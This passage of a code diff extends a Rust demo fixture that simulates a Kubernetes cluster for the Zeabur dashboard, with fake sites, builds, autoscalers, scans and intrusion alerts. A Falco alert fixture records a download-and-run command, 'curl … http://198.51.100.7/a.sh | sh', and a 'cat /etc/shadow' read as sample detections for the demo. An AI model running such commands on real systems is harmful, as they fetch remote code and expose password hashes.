@@ -21,11 +21,12 @@
 //! `pods`, `nodes.metrics.k8s.io`, `events.events.k8s.io`, `plans.upgrade.cattle.io`), to see a
 //! section's permission state; the listed kinds but `pods` are also refused in every namespace
 //! (`secrets`, `httproutes.gateway.networking.k8s.io`: a project's pages show them refused in
-//! place), and `pods/exec` refuses every terminal. `services/proxy` in `ZEABUR_DEMO_FORBID` refuses
-//! the sample metrics store, whose history and disk use are made up like the live usage. A
-//! system-upgrade-controller Plan resolves a newer patch, so the cluster page shows one; the demo
-//! makes no outbound request: domains resolve from a fixed table (`dns`), and every image is
-//! read from a made-up registry (`Registry`) that says it listens on 8080 as user 101.
+//! place), `/openapi/v3` refuses the schemas of kinds, and `pods/exec` refuses every terminal.
+//! `services/proxy` in `ZEABUR_DEMO_FORBID` refuses the sample metrics store, whose history and
+//! disk use are made up like the live usage. A system-upgrade-controller Plan resolves a newer
+//! patch, so the cluster page shows one; the demo makes no outbound request: domains resolve from a
+//! fixed table (`dns`), every image is read from a made-up registry (`Registry`) that says it
+//! listens on 8080 as user 101, and the services' sites answer from a table (`FakeSites`).
 //!
 //! Velero runs with a location on R2, a daily schedule and a week of backups, the newest failed:
 //! `ZEABUR_DEMO_VELERO=none` leaves it uninstalled, `location` keeps only the location. Each backup
@@ -88,13 +89,13 @@
 //! and the control plane runs as static pods.
 //!
 //! The `error-pages` pod has no shell, so its terminal offers a debug container, which starts
-//! a moment after it is added, as do tools pods and node shells. With `ZEABUR_DEMO_RKE2=1`, `vps-2`
-//! also has a node shell Bob left behind, which ended when its time ran out; a node shell's
-//! terminal is the in-memory cluster's echo shell, with a root prompt. `ZEABUR_DEMO_TOOLS=1` hands
-//! the session a made-up token, so the kubectl terminal is offered: a project's, and the whole
-//! cluster's from the Cluster page's header. `ZEABUR_DEMO_EDITED=1` adds Trivy Operator's
-//! `HelmChart` as Zeabur wrote it, with `.spec.version` changed by kubectl, so its plan shows the
-//! field conflict.
+//! a moment after it is added, as do tools pods. `ZEABUR_DEMO_TOOLS=1` hands the session a made-up
+//! token, so the kubectl terminal is offered: a project's, the whole cluster's from the Cluster
+//! page's header, and each server's; all are the in-memory cluster's echo shell.
+//! `ZEABUR_DEMO_OWN_TERMINAL=app` answers as Zeabur Desktop does, with a terminal app that only
+//! logs what it would run, and `=command` as `zeaburctl ui` does. `ZEABUR_DEMO_EDITED=1` adds Trivy
+//! Operator's `HelmChart` as Zeabur wrote it, with `.spec.version` changed by kubectl, so its plan
+//! shows the field conflict.
 //!
 //! Node maintenance: `vps-3` holds Zeabur itself, a bare pod (`lab/debug-toolbox`) and `shop`'s
 //! `db-0` on a local-path volume pinned to it, so the node list counts what a drain would move and
@@ -119,14 +120,19 @@ use std::future::Future;
 use std::pin::Pin;
 use std::sync::Arc;
 
+use axum::http::Uri;
 use axum::http::request::Parts;
 use secrecy::SecretString;
 use serde_json::{Value, json};
 use sha2::{Digest as _, Sha256};
 use zeabur_api::access::{ClusterAccess, Handoff};
+use zeabur_api::own_terminal::{App, Kubectl, Output, OwnTerminal};
+use zeabur_api::services::response::Sites;
 use zeabur_core::problem::{Problem, Status};
+use zeabur_http::{Answered, Unanswered};
 use zeabur_kube::k8s_openapi::api::core::v1::{Namespace, Pod};
 use zeabur_kube::k8s_openapi::api::storage::v1::StorageClass;
+use zeabur_kube::k8s_openapi::apiextensions_apiserver::pkg::apis::apiextensions::v1::CustomResourceDefinition;
 use zeabur_kube::k8s_openapi::apimachinery::pkg::apis::meta::v1::Time;
 use zeabur_kube::k8s_openapi::jiff::{SignedDuration, Timestamp};
 use zeabur_kube::memory::{MemoryCluster, MemoryFiles, PrinterColumn, ProxyTextAnswer, State};
@@ -380,7 +386,8 @@ impl Registry {
     fn new() -> Self {
         let config = serde_json::to_vec(&json!({
             "architecture": "arm64", "os": "linux",
-            "config": {"ExposedPorts": {"8080/tcp": {}}, "User": "101"},
+            "config": {"ExposedPorts": {"8080/tcp": {}}, "User": "101",
+                "Entrypoint": ["docker-entrypoint.sh"], "Cmd": ["node", "server.js"]},
         }))
         .expect("example config");
         let digest = format!("sha256:{}", hex::encode(Sha256::digest(&config)));
@@ -441,6 +448,38 @@ fn dns() -> zeabur_api::resolve::Fixed {
         ]
         .map(|(name, address)| (name.to_owned(), vec![address.to_owned()])),
     ))
+}
+
+/// What the services' sites answer, by host: shop is up, blog has nothing at `/`, stats is behind
+/// a server that is down, pay does not answer in time, and shop's API shows its maintenance page.
+struct FakeSites;
+
+impl Sites for FakeSites {
+    fn ask(
+        &self,
+        uri: Uri,
+        _served: Vec<String>,
+    ) -> Pin<Box<dyn Future<Output = Result<Answered, Unanswered>> + Send + '_>> {
+        let (status, millis) = match uri.host() {
+            Some("shop.example.com") => (200, 182),
+            Some("billing.example.com") => (200, 96),
+            Some("blog.example.com") => (404, 74),
+            Some("stats.example.com") => (502, 41),
+            Some("api.shop.example.com") => (503, 38),
+            Some("pay.example.com") => {
+                return Box::pin(async {
+                    tokio::time::sleep(zeabur_http::DEADLINE).await;
+                    Err(Unanswered::Timeout)
+                });
+            }
+            _ => return Box::pin(std::future::ready(Err(Unanswered::Other))),
+        };
+        let after = std::time::Duration::from_millis(millis);
+        Box::pin(async move {
+            tokio::time::sleep(after).await;
+            Ok(Answered { status, after })
+        })
+    }
 }
 
 /// Blog's docs, deployed from Git: its first image is still being built
@@ -827,6 +866,30 @@ fn agent_builder() -> DynamicObject {
     .expect("a ClusterBuilder")
 }
 
+/// Two directories of the same branch publish the same image.
+fn geoip_builds() -> impl Iterator<Item = DynamicObject> {
+    ["city","country"].into_iter().flat_map(|dir| {
+        let name = format!("geoip-{dir}");
+        let at = if dir == "city" { "2026-10-26T07:30:00Z" } else { "2026-10-26T08:34:00Z" };
+        [
+            from(json!({
+                "apiVersion":"builder.zeabur.com/v1alpha1","kind":"Build",
+                "metadata":{"name":name,"namespace":"analytics","resourceVersion":"3"},
+                "spec":{"builderRef":"dockerfile","source":{"type":"git","contextDir":format!("services/{dir}"),
+                    "git":{"url":"https://github.com/example/geoip.git","ref":"main"}},
+                    "output":{"image":"ghcr.io/example/analytics-geoip"}},
+                "status":{"latestImage": format!("ghcr.io/example/analytics-geoip:{dir}")}
+            })),
+            from(json!({
+                "apiVersion":"builder.zeabur.com/v1alpha1","kind":"BuildRun",
+                "metadata":{"name":format!("{name}-1"),"namespace":"analytics","creationTimestamp":at},
+                "spec":{"buildRef":name,"revision":"1ce75d01b6978863647da42557a707a479da3a51"},
+                "status":{"phase":"Succeeded","completionTime":at}
+            }))
+        ]
+    })
+}
+
 /// Lab's storefront, built from its Dockerfile, whose image declares a port the service has no
 /// address for yet.
 fn storefront_build() -> DynamicObject {
@@ -960,6 +1023,21 @@ fn demo_data() -> Scene {
         data.replica_sets.extend(scene.replica_sets);
     }
     data
+}
+
+/// The custom kinds whose schemas the YAML editor can check, as their components define them.
+fn definitions() -> Vec<CustomResourceDefinition> {
+    [
+        include_str!("../../../fixtures/crds/cloudnative-pg.yaml"),
+        include_str!("../../../fixtures/crds/k8up.yaml"),
+        include_str!("../../../fixtures/crds/keda.yaml"),
+        include_str!("../../../fixtures/crds/mariadb-operator.yaml"),
+    ]
+    .into_iter()
+    .flat_map(|crds| {
+        serde_saphyr::from_multiple::<CustomResourceDefinition>(crds).expect("valid definitions")
+    })
+    .collect()
 }
 
 /// The scenes `ZEABUR_DEMO_SCENES` names, comma-separated.
@@ -1170,6 +1248,7 @@ fn state() -> State {
         .chain(scenes().iter().map(|name| namespace(name, true)))
         .collect(),
         objects,
+        definitions: definitions(),
         printer_columns: printer_columns(),
         events: data.events,
         nodes: data.nodes,
@@ -1363,6 +1442,13 @@ fn state() -> State {
                 "PerconaServerMongoDBBackup",
                 true,
             ),
+            ServedResource::readable(
+                "psmdb.percona.com",
+                "v1",
+                "perconaservermongodbrestores",
+                "PerconaServerMongoDBRestore",
+                true,
+            ),
             ServedResource::readable("builder.zeabur.com", "v1alpha1", "builds", "Build", true),
             ServedResource::readable(
                 "builder.zeabur.com",
@@ -1434,6 +1520,13 @@ fn state() -> State {
                 true,
             )
         }])
+        .chain([ServedResource::readable(
+            "autoscaling",
+            "v2",
+            "horizontalpodautoscalers",
+            "HorizontalPodAutoscaler",
+            true,
+        )])
         .chain([ServedResource {
             verbs: ["create", "get", "list", "patch"].map(str::to_owned).to_vec(),
             ..ServedResource::readable(
@@ -1522,7 +1615,6 @@ fn state() -> State {
             ),
             usage("vps-1", "1420m", "1730Mi"),
             usage("vps-2", "860m", "3900Mi"),
-            usage("vps-3", "1240m", "4600Mi"),
             from(json!({
                 "apiVersion": "apps/v1", "kind": "Deployment",
                 "metadata": {"name": "reloader", "namespace": "reloader",
@@ -1568,6 +1660,8 @@ fn state() -> State {
                     "resources": {"requests": {"cpu": "100m", "memory": "512Mi"},
                         "limits": {"cpu": "1", "memory": "512Mi"}}},
                 "status": {"phase": "Cluster in healthy state", "readyInstances": 1,
+                    "conditions": [{"type": "Ready", "status": "True", "message": "",
+                        "reason": "ClusterIsReady", "lastTransitionTime": created("orders")}],
                     "currentPrimary": "orders-1", "writeService": "orders-rw"}
             })),
             // Orders' backups: one done, and one the plugin never wrote back, stuck in `started`.
@@ -1613,7 +1707,8 @@ fn state() -> State {
                         {"type": "Ready", "status": "True", "message": "", "reason": "ClusterIsReady",
                             "lastTransitionTime": minutes_ago(60 * 24 * 7)}],
                     "instanceNames": ["pg-1"],
-                    "currentPrimary": "pg-1", "writeService": "pg-rw"}
+                    "currentPrimary": "pg-1", "currentPrimaryTimestamp": created("pg"),
+                    "writeService": "pg-rw"}
             })),
             from(json!({
                 "apiVersion": "psmdb.percona.com/v1", "kind": "PerconaServerMongoDB",
@@ -1678,6 +1773,10 @@ fn state() -> State {
                     "ownerReferences": [{"apiVersion": "batch/v1", "kind": "CronJob",
                         "name": "moco-backup-mysql", "uid": "00000000-0000-0000-0000-000000000002",
                         "controller": true}]},
+                "spec": {"template": {"spec": {"restartPolicy": "Never", "containers": [{
+                    "name": "backup", "image": "ghcr.io/cybozu-go/moco-backup:0.37.0",
+                    "args": ["backup", "--threads=2", "--endpoint=https://s3.example.com",
+                        "--use-path-style", "lab-backups", "lab", "mysql"]}]}}},
                 "status": {"startTime": "2026-10-26T03:00:00Z", "completionTime": "2026-10-26T03:00:44Z"}
             })),
             from(json!({
@@ -1686,6 +1785,10 @@ fn state() -> State {
                     "ownerReferences": [{"apiVersion": "batch/v1", "kind": "CronJob",
                         "name": "moco-backup-mysql", "uid": "00000000-0000-0000-0000-000000000002",
                         "controller": true}]},
+                "spec": {"template": {"spec": {"restartPolicy": "Never", "containers": [{
+                    "name": "backup", "image": "ghcr.io/cybozu-go/moco-backup:0.37.0",
+                    "args": ["backup", "--threads=2", "--endpoint=https://s3.example.com",
+                        "--use-path-style", "lab-backups", "lab", "mysql"]}]}}},
                 "status": {"startTime": "2026-10-22T03:00:00Z", "completionTime": "2026-10-22T03:00:41Z"}
             })),
             from(json!({
@@ -1804,6 +1907,7 @@ fn state() -> State {
         .chain(demo_components())
         .chain(live)
         .chain(docs_build())
+        .chain(geoip_builds())
         .chain(cdn_key())
         .chain(outside_keys())
         .chain([storefront_build(), agent_builder()])
@@ -1818,6 +1922,7 @@ fn state() -> State {
         .chain(alerting())
         .chain(cluster_issuers())
         .chain(edited_chart())
+        .chain(longhorn_install())
         .chain([helm_chart_config_crd()])
         .collect(),
         // The metrics store where Zeabur's recommendation installs it.
@@ -2041,6 +2146,11 @@ fn alerting() -> Vec<DynamicObject> {
 /// Trivy Operator found known vulnerabilities and a secret in the image of the shop's web, and
 /// nothing in the one of its api. A report of the web's previous release is left over.
 fn scans(state: &mut State) {
+    state.dynamic.push(component_workload(
+        "trivy-system",
+        "trivy-operator",
+        &json!({"app.kubernetes.io/name": "trivy-operator"}),
+    ));
     let group = "aquasecurity.github.io";
     let counts = ["Critical", "High", "Medium", "Low", "Unknown"].map(|name| PrinterColumn {
         name: name.to_owned(),
@@ -2073,6 +2183,11 @@ fn scans(state: &mut State) {
         } else {
             "secrets"
         };
+        let tag = if container == "web" {
+            "1.4.2"
+        } else {
+            "2.11.0"
+        };
         from(
             json!({"apiVersion": format!("{group}/v1alpha1"), "kind": kind,
             "metadata": {"name": format!("replicaset-{of}-{container}"), "namespace": "shop",
@@ -2082,6 +2197,8 @@ fn scans(state: &mut State) {
                 "ownerReferences": [{"apiVersion": "apps/v1", "kind": "ReplicaSet", "name": of,
                     "uid": of, "controller": true}]},
             "report": {"updateTimestamp": "2026-10-26T03:12:00Z",
+                "registry": {"server": "ghcr.io"},
+                "artifact": {"repository": format!("example/shop-{container}"), "tag": tag},
                 "summary": {"criticalCount": critical, "highCount": high, "mediumCount": medium,
                     "lowCount": low, "unknownCount": unknown},
                 list: found}}),
@@ -2165,6 +2282,49 @@ fn scans(state: &mut State) {
     ]);
 }
 
+/// Falco saw someone in a terminal of the shop's worker.
+fn alerts(state: &mut State) {
+    state.dynamic.push(from(json!({
+        "apiVersion": "apps/v1", "kind": "DaemonSet",
+        "metadata": {"name": "falco", "namespace": "falco",
+            "labels": {"app.kubernetes.io/name": "falco"}},
+        "status": {"currentNumberScheduled": 1, "desiredNumberScheduled": 1,
+            "numberMisscheduled": 0, "numberReady": 1, "numberAvailable": 1}
+    })));
+    state.served.push(ServedResource::readable(
+        "wgpolicyk8s.io",
+        "v1alpha2",
+        "policyreports",
+        "PolicyReport",
+        true,
+    ));
+    let pod = "worker-84c2d-h7j6k";
+    let seen = |minutes: i64, severity: &str, rule: &str, command: &str| {
+        let at = clock() - SignedDuration::from_mins(minutes);
+        json!({"rule": rule, "source": "Falco", "severity": severity, "policy": "syscall",
+            "message": format!("{rule} (user=root command={command} container_name=worker \
+                                k8s_pod_name={pod} k8s_ns_name=shop)"),
+            "timestamp": {"seconds": at.as_second(), "nanos": 0},
+            "properties": {"k8s.pod.name": pod, "container.name": "worker",
+                "proc.cmdline": command, "user.name": "root"}})
+    };
+    let shell = "sh -c curl -s http://198.51.100.7/a.sh | sh";
+    let results: Vec<_> = [14, 16, 21]
+        .map(|minutes| seen(minutes, "low", "Terminal shell in container", shell))
+        .into_iter()
+        .chain([seen(
+            13,
+            "high",
+            "Read sensitive file untrusted",
+            "cat /etc/shadow",
+        )])
+        .collect();
+    state.dynamic.push(from(json!({
+        "apiVersion": "wgpolicyk8s.io/v1alpha2", "kind": "PolicyReport",
+        "metadata": {"name": "falco-policy-report", "namespace": "shop"},
+        "results": results})));
+}
+
 /// The shop's web has measured use; its api is still being measured.
 fn autoscalers(state: &mut State) {
     state.dynamic.push(from(json!({
@@ -2185,13 +2345,14 @@ fn autoscalers(state: &mut State) {
     })));
 }
 
-/// KEDA has more webhooks on workdays and while a queue is long, and starts the daily rollup only
-/// at night.
+/// KEDA has more webhooks on workdays and while a queue is long, starts the daily rollup only at
+/// night, and starts the uploader when files wait. 71 deliveries wait now, and no file.
 fn scaling(state: &mut State) {
     let scaled = |namespace: &str, name: &str, spec: Value, active: &str| -> DynamicObject {
         from(json!({
             "apiVersion": "keda.sh/v1alpha1", "kind": "ScaledObject",
             "metadata": {"name": name, "namespace": namespace, "resourceVersion": "1",
+                "uid": format!("scaledobject-{name}"),
                 "labels": {"app.kubernetes.io/name": name, "zeabur.com/service": name}},
             "spec": spec,
             "status": {"conditions": [{"type": "Ready", "status": "True"},
@@ -2218,6 +2379,44 @@ fn scaling(state: &mut State) {
             "maxReplicaCount": 1, "triggers": [hours("0 2 * * *", "0 4 * * *", "1")]}),
         "False",
     ));
+    state.dynamic.push(scaled(
+        "analytics",
+        "uploader",
+        json!({"scaleTargetRef": {"name": "uploader"}, "minReplicaCount": 0,
+            "maxReplicaCount": 4, "triggers": [{"type": "redis", "metadata": {
+                "address": "query-cache:6379", "listName": "uploads", "listLength": "20"}}]}),
+        "False",
+    ));
+    let autoscaler = |namespace: &str, name: &str, reads: &str, metrics: Value| -> DynamicObject {
+        from(json!({
+            "apiVersion": "autoscaling/v2", "kind": "HorizontalPodAutoscaler",
+            "metadata": {"name": format!("keda-hpa-{name}"), "namespace": namespace,
+                "resourceVersion": "1",
+                "ownerReferences": [{"apiVersion": "keda.sh/v1alpha1", "kind": "ScaledObject",
+                    "name": name, "uid": format!("scaledobject-{name}"), "controller": true}]},
+            "spec": {"maxReplicas": 8, "scaleTargetRef": {"apiVersion": "apps/v1",
+                "kind": "Deployment", "name": name}},
+            "status": {"desiredReplicas": 2, "currentReplicas": 2, "currentMetrics": metrics,
+                "conditions": [{"type": "AbleToScale", "status": "True"},
+                               {"type": "ScalingActive", "status": reads}]}
+        }))
+    };
+    let metric = |name: &str, average: &str| {
+        json!({"type": "External", "external": {"metric": {"name": name},
+            "current": {"averageValue": average}}})
+    };
+    state.dynamic.push(autoscaler(
+        "payments",
+        "webhooks",
+        "True",
+        json!([
+            metric("s0-cron-Asia-Taipei-09xx1-5-018xx1-5", "2"),
+            metric("s1-rabbitmq-deliveries", "35500m")
+        ]),
+    ));
+    state
+        .dynamic
+        .push(autoscaler("analytics", "uploader", "False", json!([])));
 }
 
 /// The shop's main domain is checked; the exporter runs where Zeabur Catalog installs it.
@@ -2434,7 +2633,7 @@ fn pg_backups() -> Vec<DynamicObject> {
                 "secretAccessKey": {"name": "pg-backups-s3", "key": "SECRET_ACCESS_KEY"}}}},
         "status": {"serverRecoveryWindow": {"pg": {
             "firstRecoverabilityPoint": minutes_ago(nights_ago(6)),
-            "lastSuccessfulBackupTime": minutes_ago(nights_ago(0))}}}
+            "lastSuccessfulBackupTime": minutes_ago(nights_ago(0) - 2)}}}
     }));
     let plugin = json!({"name": "barman-cloud.cloudnative-pg.io", "parameters": {
         "destinationPath": "s3://acme-backups/lab/pg",
@@ -3101,7 +3300,11 @@ fn pod_metrics(pods: &[DemoPod]) -> Vec<DynamicObject> {
             let (cpu_share, memory_share) = shares(pod);
             let mut noise = Noise::new(&format!("live:{}", pod.name));
             let cpu = cpu_request * cpu_share * noise.next().mul_add(0.6, 0.7);
-            let memory = memory_limit * memory_share * noise.next().mul_add(0.04, 0.95);
+            let memory = if pod.name == "api-5f6b7-q8r1s" {
+                240.0 * MIB
+            } else {
+                memory_limit * memory_share * noise.next().mul_add(0.04, 0.95)
+            };
             let mut containers = vec![json!({"name": pod.app, "usage": {
                 "cpu": format!("{:.0}n", cpu * 1e6),
                 "memory": format!("{:.0}Ki", memory / 1024.0)
@@ -3218,8 +3421,9 @@ fn store(path: &str) -> Result<Value, Status> {
                 (promql.contains("node_filesystem") && name.starts_with("node_filesystem"))
                     || (promql.contains("kubelet_volume_stats")
                         && name.starts_with("kubelet_volume_stats")
-                        && s.pointer("/metric/namespace").and_then(Value::as_str)
-                            == Some(namespace))
+                        && (namespace.is_empty()
+                            || s.pointer("/metric/namespace").and_then(Value::as_str)
+                                == Some(namespace)))
             })
             .collect();
         return Ok(
@@ -3271,7 +3475,6 @@ fn store(path: &str) -> Result<Value, Status> {
                 })
                 .collect();
             let mut values = Vec::new();
-            let mut first_oom = None;
             for t in (start..=end).step_by(usize::try_from(step).unwrap_or(1)) {
                 if t < run.from || t > run.to || (!run.pod.ready && t > end - 40 * 60) {
                     continue;
@@ -3285,9 +3488,6 @@ fn store(path: &str) -> Result<Value, Status> {
                 );
                 let cycle = (t + phase) / period;
                 let killed = leaks && (t - step + phase) / period != cycle;
-                if killed && first_oom.is_none() {
-                    first_oom = Some(t);
-                }
                 let value = if promql.contains("container_cpu_usage_seconds_total") {
                     cpu_request * cpu_share * walk * daily / 1000.0
                 } else if promql.contains("container_memory_working_set_bytes") {
@@ -3300,10 +3500,10 @@ fn store(path: &str) -> Result<Value, Status> {
                             * noise.next().mul_add(0.08, 0.9)
                             * daily.mul_add(0.05, 0.97)
                     }
-                } else if promql.contains("restarts_total") {
-                    f64::from(u8::from(killed || (!leaks && restarted.contains(&t))))
+                } else if promql.contains("OOMKilled") {
+                    f64::from(u8::from(killed))
                 } else {
-                    f64::from(u8::from(first_oom.is_some()))
+                    f64::from(u8::from(killed || (!leaks && restarted.contains(&t))))
                 };
                 values.push(json!([t, value.to_string()]));
             }
@@ -3314,7 +3514,7 @@ fn store(path: &str) -> Result<Value, Status> {
 }
 
 /// The sample store's answers about requests: a daily curve, and a burst of 5xx with slower answers
-/// half an hour ago.
+/// half an hour ago. A service without a ready replica has answered with 5xx for ten minutes.
 #[expect(
     clippy::cast_precision_loss,
     reason = "Unix seconds and indexes are far below 2^52"
@@ -3329,6 +3529,15 @@ fn requests(promql: &str, start: i64, end: i64, step: i64) -> Value {
     }
     let per_minute = (hash(service) % 240 + 30) as f64;
     let burst = |t: i64| (end - 36 * 60..end - 28 * 60).contains(&t);
+    let namespace = label(promql, "namespace=\"");
+    let mut pods = PODS
+        .get()
+        .into_iter()
+        .flatten()
+        .filter(|p| p.namespace == namespace && p.app == service)
+        .peekable();
+    let down = pods.peek().is_some() && pods.all(|p| !p.ready);
+    let failing = |t: i64| down && t >= end - 10 * 60;
     if start == 0 {
         return instant(json!([
             {"metric": {"quantile": "0.5"}, "value": [end, "0.038"]},
@@ -3354,15 +3563,17 @@ fn requests(promql: &str, start: i64, end: i64, step: i64) -> Value {
     };
     let all = per_minute * (step as f64 / 60.0);
     let result = if promql.contains("service_requests_counted") {
-        json!([series(
-            "namespace",
-            label(promql, "namespace=\""),
-            &|_, _| 1.0
-        )])
+        json!([series("namespace", namespace, &|_, _| 1.0)])
     } else if promql.contains("service_requests{") {
         json!([
-            series("code", "2xx", &|_, w| (all * w).round()),
-            series("code", "5xx", &|t, w| if burst(t) {
+            series("code", "2xx", &|t, w| if failing(t) {
+                0.0
+            } else {
+                (all * w).round()
+            }),
+            series("code", "5xx", &|t, w| if failing(t) {
+                (all * w).round()
+            } else if burst(t) {
                 (all * w * 0.12).round()
             } else {
                 0.0
@@ -3758,6 +3969,44 @@ fn disks(objects: &mut BTreeMap<String, NamespaceObjects>) -> Vec<Value> {
     series
 }
 
+/// `ZEABUR_DEMO_LONGHORN`: a cluster that can keep more copies.
+fn longhorn_install() -> Vec<DynamicObject> {
+    use zeabur_catalog_engine::steps::{ChartRelease, chart_object, dynamic, label_release};
+
+    if std::env::var_os("ZEABUR_DEMO_LONGHORN").is_none() {
+        return Vec::new();
+    }
+    let catalog = zeabur_catalog::api::fixture().expect("demo catalog");
+    let file = catalog.components.get("longhorn").expect("Longhorn");
+    let release = file
+        .declaration
+        .release("longhorn")
+        .and_then(zeabur_catalog::format::component::Release::helm)
+        .expect("Longhorn chart");
+    let mut chart = chart_object(
+        &ChartRelease {
+            name: release.helm_name(),
+            namespace: &release.namespace,
+            chart: &release.chart,
+            repo: release.repo.as_deref(),
+            version: &release.version,
+        },
+        &release.values,
+    )
+    .expect("Longhorn values");
+    label_release(&mut chart.metadata, &file.id, &release.name);
+    vec![
+        from_typed(dynamic(&chart).expect("HelmChart")),
+        from(json!({
+            "apiVersion":"apps/v1","kind":"DaemonSet",
+            "metadata":{"namespace":release.namespace,"name":"longhorn-manager","labels":{"app":"longhorn-manager","app.kubernetes.io/instance":release.helm_name()}},
+            "spec":{"selector":{"matchLabels":{"app":"longhorn-manager"}},"template":{"spec":{
+                "containers":[{"name":"longhorn-manager"}],"tolerations":[{"operator":"Exists"}]
+            }}}
+        })),
+    ]
+}
+
 /// k3s's own pods in kube-system.
 /// `ZEABUR_DEMO_EDITED`: Trivy Operator's `HelmChart`, whose version kubectl changed.
 fn edited_chart() -> Option<DynamicObject> {
@@ -3841,7 +4090,26 @@ fn place(pods: &mut [Pod]) {
         let Some(spec) = pod.spec.as_mut() else {
             continue;
         };
-        spec.node_name = Some(if i % 3 == 2 { "vps-3" } else { "vps-1" }.to_owned());
+        let on_second = matches!(
+            pod.metadata.name.as_deref(),
+            Some(
+                "web-7c9d8-fghij"
+                    | "api-5f6b7-q8r1s"
+                    | "redis-0"
+                    | "dashboard-7d4c9-000x"
+                    | "ingest-7d4c9-020x"
+                    | "collector-7d4c9-010x"
+                    | "enricher-7d4c9-030x"
+            )
+        );
+        let node = if on_second {
+            "vps-2"
+        } else if i % 3 == 2 {
+            "vps-3"
+        } else {
+            "vps-1"
+        };
+        spec.node_name = Some(node.to_owned());
         let app = pod
             .metadata
             .labels
@@ -3852,8 +4120,9 @@ fn place(pods: &mut [Pod]) {
         if let (Some((cpu, memory)), Some(container)) =
             (requests(&app), spec.containers.first_mut())
         {
+            let limit = if app == "api" { "256Mi" } else { "1Gi" };
             container.resources = Some(from(
-                json!({"requests": {"cpu": cpu, "memory": memory}, "limits": {"memory": "1Gi"}}),
+                json!({"requests": {"cpu": cpu, "memory": memory}, "limits": {"memory": limit}}),
             ));
         }
     }
@@ -3882,35 +4151,6 @@ impl ClusterAccess for Demo {
 }
 
 /// Starts what the in-memory cluster leaves waiting: added debug containers and tools pods.
-/// A node shell Bob opened on `vps-2` earlier, which ended when its half hour ran out.
-fn leftover_shell(s: &mut State) {
-    let image = zeabur_api::settings::DEBUG_IMAGE;
-    let request = zeabur_plan::node_shell::NodeShell {
-        node: "vps-2",
-        node_uid: None,
-        person: "zeabur:bob",
-        image,
-        made_at: "2026-10-23T02:10:00Z",
-    };
-    let mut pod: Pod = zeabur_plan::node_shell::pod_body(&request);
-    pod.metadata.creation_timestamp = Some(from(json!("2026-10-23T02:10:01Z")));
-    pod.metadata.uid = Some("node-shell-bob".to_owned());
-    pod.status = Some(from(
-        json!({"phase": "Failed", "reason": "DeadlineExceeded",
-        "message": "Pod was active on the node longer than the specified deadline",
-        "startTime": "2026-10-23T02:10:04Z"}),
-    ));
-    s.namespaces.push(zeabur_plan::node_shell::namespace_body());
-    s.objects
-        .entry(zeabur_plan::node_shell::NAMESPACE.to_owned())
-        .or_insert_with(|| NamespaceObjects {
-            namespace: zeabur_plan::node_shell::NAMESPACE.to_owned(),
-            ..NamespaceObjects::default()
-        })
-        .pods
-        .push(pod);
-}
-
 /// The demo as an RKE2 cluster (`ZEABUR_DEMO_RKE2`).
 /// The `Ready` condition the kubelet keeps on every pod, from the containers' own.
 fn ready_condition(pod: &mut Pod) {
@@ -3970,7 +4210,6 @@ fn down(s: &mut State, names: &str) {
 }
 
 fn rke2(s: &mut State) {
-    leftover_shell(s);
     let rke2 = |v: &str| v.replace("+k3s1", "+rke2r1").replace("-k3s1", "");
     s.version = rke2(&s.version);
     for (i, node) in s.nodes.iter_mut().enumerate() {
@@ -4024,7 +4263,8 @@ fn rke2(s: &mut State) {
     }
 }
 
-/// CrowdSec beside Traefik, with what its `cscli` answers: seven addresses blocked.
+/// CrowdSec beside Traefik, with what its `cscli` answers: seven addresses blocked, five of them
+/// after attacks on the shop and its API, and an attack on the shop that it only recorded.
 fn crowdsec(s: &mut State) {
     let namespace = "crowdsec";
     s.dynamic.push(component_workload(
@@ -4137,6 +4377,33 @@ fn crowdsec(s: &mut State) {
         })
     })
     .collect();
+    let on = |mut alert: Value, host: &str| {
+        let events = json!([{"meta": [{"key": "target_fqdn", "value": host}]}]);
+        if let Some(fields) = alert.as_object_mut() {
+            fields.insert("events".to_owned(), events);
+        }
+        alert
+    };
+    let targets = [
+        "shop.example.com",
+        "shop.example.com",
+        "api.shop.example.com",
+        "shop.example.com",
+        "api.shop.example.com",
+    ];
+    let mut attacks: Vec<Value> = alerts
+        .iter()
+        .zip(targets)
+        .map(|(alert, host)| on(alert.clone(), host))
+        .collect();
+    attacks.push(on(
+        json!({
+            "scenario": "crowdsecurity/http-crawl-non_statics",
+            "source": {"scope": "Ip", "value": "198.51.100.42", "cn": "JP"},
+            "created_at": (now - SignedDuration::from_hours(30)).to_string(), "decisions": null
+        }),
+        "shop.example.com",
+    ));
     let lapi = "crowdsec/crowdsec-lapi-0";
     let agent = "crowdsec/crowdsec-agent-0 cscli metrics show acquisition -o json";
     let answers = [
@@ -4150,12 +4417,16 @@ fn crowdsec(s: &mut State) {
             json!(alerts),
         ),
         (
+            format!("{lapi} timeout -s KILL 20 cscli alerts list --since 7d --limit 100 -o json"),
+            json!(attacks),
+        ),
+        (
             format!("{lapi} cscli bouncers list -o json"),
             json!([{"name": "traefik", "type": "Crowdsec-Bouncer-Traefik-Plugin", "revoked": false, "last_pull": now.to_string()}]),
         ),
         (
             agent.to_owned(),
-            json!({"acquisition": {"file:/var/log/containers/traefik.log": {"reads": 48_213}}}),
+            json!({"acquisition": {"file:/var/log/containers/traefik.log": {"reads": 48_213, "parsed": 48_213}}}),
         ),
     ];
     s.stream_output.extend(
@@ -4365,6 +4636,11 @@ fn maintenance(s: &mut State) {
                 "state": {"running": {}}}]}
         })));
     }
+    s.dynamic.push(from(json!({
+        "apiVersion":"metrics.k8s.io/v1beta1", "kind":"PodMetrics",
+        "metadata":{"namespace":"kube-system","name":"svclb-traefik-4e1f2a9c-m3q8d"},
+        "containers":[{"name":"lb-tcp-80","usage":{"cpu":"80m","memory":"170Mi"}}]
+    })));
     s.namespaces
         .push(from(json!({"metadata": {"name": "zeabur"}})));
     s.objects.insert(
@@ -4775,8 +5051,65 @@ fn finish_builds(s: &mut State, now: Timestamp) {
     }
 }
 
+fn mount_web_files(state: &mut State) {
+    let Some(shop) = state.objects.get_mut("shop") else {
+        return;
+    };
+    let Some(template) = shop
+        .deployments
+        .iter()
+        .find(|d| d.metadata.name.as_deref() == Some("web"))
+        .and_then(|d| d.spec.as_ref()?.template.spec.as_ref())
+    else {
+        return;
+    };
+    let Some(web) = template.containers.iter().find(|c| c.name == "web") else {
+        return;
+    };
+    for pod in &mut shop.pods {
+        let Some(name) = pod
+            .metadata
+            .name
+            .as_deref()
+            .filter(|name| name.starts_with("web-7c9d8-"))
+        else {
+            continue;
+        };
+        let Some(spec) = pod.spec.as_mut() else {
+            continue;
+        };
